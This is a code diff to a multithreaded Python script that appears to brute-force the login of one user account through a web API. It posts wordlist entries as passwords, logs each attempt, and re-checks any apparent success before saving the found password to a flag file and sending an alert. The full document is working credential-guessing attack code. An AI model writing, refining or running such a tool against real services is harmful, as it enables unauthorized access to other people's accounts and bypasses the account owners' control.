@@ -33,6 +33,9 @@ def take():
         w = words[idx]; idx += 1
         return w
 
+def ok(text):
+    return '"success":true' in text.replace(" ", "")
+
 def worker():
     global consumed
     s = requests.Session()
@@ -55,12 +58,19 @@ def worker():
             continue
         with lock:
             consumed += 1
-        if '"success":true' in r.text.replace(" ", ""):
-            open("found.flag", "w").write(w)
-            ntf("FOUND: " + w)
-            print("FOUND:", w, flush=True)
-            stop.set()
-            return
+        with open("done.txt", "a", encoding="utf-8") as f:
+            f.write(w + "\n")
+        if ok(r.text):
+            try:
+                r2 = s.post(API, data={"username-or-email": USER, "password": w}, timeout=15)
+            except Exception:
+                r2 = r
+            if ok(r2.text):
+                open("found.flag", "w").write(w)
+                ntf("FOUND: " + w)
+                print("FOUND:", w, flush=True)
+                stop.set()
+                return
         time.sleep(DELAY)
 
 def reporter():
